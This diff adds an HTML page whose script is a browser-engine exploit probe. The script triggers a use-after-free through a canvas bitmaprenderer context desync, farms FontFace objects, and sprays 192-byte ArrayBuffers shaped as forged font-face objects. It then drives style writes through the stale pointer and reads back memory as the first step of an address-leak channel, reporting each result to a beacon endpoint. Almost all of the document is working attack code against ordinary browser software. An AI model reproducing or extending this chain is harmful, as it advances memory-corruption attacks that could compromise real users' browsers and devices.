@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>p926 forged-null walk survival on 14.23</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;font-size:12px">
+<pre id="probe">p926 booting…</pre>
+<div id="probe" style="font-family:'p926fam'">p926</div>
+<script>
+// ============================================================================
+// p926 — rung 1 of the zero-wash-era stage-2 ladder [14.23 single-shot]
+//
+// prior art (banked rows):
+//   p599 v4a: NULL table at +0x58 survives the GC-destructor walk cleanly
+//     (removeClient skips null; rc 3->2 observed) — 4/4 device.
+//   p599 v4i: freed-memory-is-benign-zeros; two-phase redirect survived 7/7
+//     WITHOUT any 80B spray (empty/zeros = safe 1-slot table semantics).
+//   v931 (14.22 device): post-free the engine still EXECUTES write paths
+//     through the stale face — setStyle family reached the freed buffer
+//     (fixed-point normal). Zero-wash scrubs content, not the write paths.
+//   p599 v4b: engine writes only +0x00(rc) +0x58(T) +0x68(W) +0x85 on live
+//     faces; 172 of 192 bytes remain attacker-controlled.
+//   PHASEB-LADDER10 + P924-1423-NOLEAK: 14.23 zero-washes the freed block,
+//     so the upstream RECLAIM READ lane is dead — this probe tests the
+//     WRITE lane instead (the stage-2 of the era).
+//
+// What p926 banks (rung-1 oracles):
+//   O1: a FORGED face (rc=2 seed, +0x58=NULL, +0x68=self+0x70 zeros,
+//       +0x82 status=3 discriminator) survives a full setStyle walk
+//       (style italic → fixed-point normal) without killing WebProcess.
+//   O2: post-walk readback of rc/T/W — anything the ENGINE wrote back
+//       into the forged buffer is the first addrof-channel datum of the
+//       era (vs. the v4b 14.10-write map).
+//   O3: style fixed-point: forged face family/style readback — is the
+//       v931 fixed-point (normal) the same on 14.23's era?
+//
+// No 80B spray, no second UAF, no plan machinery — pure survival+readback.
+// CRASH_CLASS: MODERATE (null-table + zeroed WeakPtr keeps every deref a
+//   no-op; status=3 discriminator distinguishes UAF write from reconstruction).
+// ============================================================================
+'use strict';
+var LOG = document.getElementById('probe');
+var PROBE = document.getElementById('probe');
+function bk(tag, d){
+  var s = String(d === undefined ? '' : d).slice(0, 160);
+  try{ fetch('/beacon/P926-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(), {keepalive:true}).catch(function(){}); }catch(e){}
+  try{ new Image().src='/beacon/P926i-'+tag+'-'+encodeURIComponent(s)+'&t='+Date.now(); }catch(e){}
+  LOG.textContent += tag+' :: '+s+'\n';
+}
+function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
+function rQ(v,off){ var x=0n; for(var k=7;k>=0;k--) x=(x<<8n)|BigInt(v[off+k]); return x; }
+function rD(v,off){ return v[off]|(v[off+1]<<8)|(v[off+2]<<16)|(v[off+3]<<24); }
+function wD(v,off,val){ v[off]=val&0xFF; v[off+1]=(val>>>8)&0xFF; v[off+2]=(val>>>16)&0xFF; v[off+3]=(val>>>24)&0xFF; }
+function hex(x){ return '0x'+x.toString(16); }
+
+async function main(){
+  bk('BOOT','u=' + navigator.userAgent.slice(0,52));
+
+  // ---- Stage 1: UAF trigger (p553 family: bitmaprenderer outer + alpha getter) ----
+  var cvs = document.createElement('canvas'); cvs.width = 256; cvs.height = 256;
+  document.body.appendChild(cvs);
+  cvs.getContext('2d').fillRect(0,0,8,8);
+  var inner = null, armed = 0;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', { configurable: true, get: function(){
+    armed++;
+    if (armed === 1){ inner = cvs.getContext('2d'); }
+    return true;
+  }});
+  var outer = cvs.getContext('bitmaprenderer', opts);
+  if (!inner || inner === outer){ bk('FATAL','trigger failed'); bk('DONE','aborted'); return; }
+  bk('T1','desync OK — inner stale, canvas now bitmaprenderer');
+
+  // ---- Stage 2: face farm through the stale window (fontStateChanged client-walk arm) ----
+  var set = document.fonts;
+  var faces = [];
+  try{
+    for (var i=0;i<4;i++){
+      var ff = new FontFace('p926fam'+i, 'local(Arial)', {weight:'normal', style:'italic', display:'block'});
+      set.add(ff); faces.push(ff);
+    }
+    bk('FARM','faces added n=4 (style=italic seeds — v931 differential style)');
+  }catch(e){ bk('FARM-EXC',String(e).slice(0,80)); }
+
+  // ---- Stage 3: reclaim spray (192B) with the FORGED shape pre-baked ----
+  var N = 64, carriers = [];
+  for (i=0;i<N;i++){
+    var ab = new ArrayBuffer(192);
+    var v = new Uint8Array(ab);
+    v[0]=2; v[1]=0; v[2]=0; v[3]=0;                 // rc seed = 2 (p599 v4i)
+    // +0x58 table = NULL (v4a law: removeClient skips null)
+    v[0x58]=0;v[0x59]=0;v[0x5A]=0;v[0x5B]=0;v[0x5C]=0;v[0x5D]=0;v[0x5E]=0;v[0x5F]=0;
+    // +0x68 WeakPtrImpl* -> self+0x70 (zeroed 16B region = "null ptr" impl: rc=0,ptr=0)
+    var wlo = 0x70; // low 4 bytes of (this AB address + 0x70) are NOT known in JS — so instead point W at a FULLY zeroed impl region INSIDE this buffer's low half: literal zeros at some offset; but engine derefs W->rc at impl+0 first. zeroed region anywhere works ONLY if pointer value is correct — we cannot know the address. SO: W=NULL is the honest no-op (v4a null elegance).
+    v[0x68]=0;v[0x69]=0;v[0x6A]=0;v[0x6B]=0;v[0x6C]=0;v[0x6D]=0;v[0x6E]=0;v[0x6F]=0;
+    v[0x82]=3;                                       // status discriminator (UAF probe law)
+    v[0x85]=0;                                       // m_mayBePurged=0 (initializeWrapper marker)
+    carriers.push(v);
+  }
+  bk('SPRAY','192B forged carriers n='+N+' (rc=2,T=NULL,W=NULL,status=3)');
+
+  // ---- Stage 4: settle + post-reclaim readback (did ANY carrier hit the face slot?) ----
+  await sleep(250);
+  var hits = [];
+  for (i=0;i<N;i++){
+    var rc = rD(carriers[i], 0);
+    var t = rQ(carriers[i], 0x58);
+    var w = rQ(carriers[i], 0x68);
+    var st = carriers[i][0x82];
+    if (rc !== 2 || t !== 0n || w !== 0n || st !== 3){
+      hits.push({i:i, rc:rc, T:t, W:w, st:st});
+    }
+  }
+  bk('HITS','carriers modified by engine: n=' + hits.length);
+  for (i=0;i<Math.min(hits.length,6);i++){
+    var h = hits[i];
+    bk('HIT','carrier['+h.i+'] rc='+h.rc+' T='+hex(h.T)+' W='+hex(h.W)+' st='+h.st);
+  }
+  if (hits.length === 0){
+    bk('O1-FAIL','no carrier hit the face slot (reclaim missed entirely)');
+    bk('DONE','rung-1 negative — forge never engaged');
+    return;
+  }
+
+  // ---- Stage 5: THE WALK — drive the still-alive write paths through the forged face ----
+  // v931 differential: setStyle on a semi-legit face path walked via document.fonts churn
+  try{
+    var probe_el = PROBE;
+    probe_el.style.fontFamily = 'p926fam0';
+    probe_el.getBoundingClientRect();
+    // trigger the family walk on every farm face (status-change path)
+    for (var f2=0; f2<faces.length; f2++){ try{ faces[f2].style = 'oblique'; }catch(e){} }
+    document.body.offsetHeight;
+    bk('WALK','setStyle oblique driven on farm faces; layout forced');
+  }catch(e){ bk('WALK-EXC',String(e).slice(0,90)); }
+
+  await sleep(200);
+
+  // ---- Stage 6: post-walk readback — the era's first write-box census ----
+  var post = 0;
+  for (i=0;i<N;i++){
+    var rc2 = rD(carriers[i], 0);
+    var t2 = rQ(carriers[i], 0x58);
+    var w2 = rQ(carriers[i], 0x68);
+    var st2 = carriers[i][0x82];
+    if (rc2 !== 2 || t2 !== 0n || w2 !== 0n || st2 !== 3){
+      post++;
+      if (post <= 6) bk('POST','carrier['+i+'] rc='+rc2+' T='+hex(t2)+' W='+hex(w2)+' st='+st2);
+    }
+  }
+  bk('ALIVE','post-walk census: modified='+post+' (WebProcess survived: TRUE)');
+  bk('STYLE-FIXEDPOINT','probe family reads as: ' + getComputedStyle(PROBE).fontFamily + ' (v931 fixed-point check on 14.23)');
+  bk('DONE','p926 complete — rung-1 banked: survival=' + (hits.length>0) + ', writebacks=' + post);
+}
+try{ main(); }catch(e){ bk('MAIN-EXC',String(e).slice(0,120)); bk('DONE','aborted'); }
+</script>
+</body>
+</html>
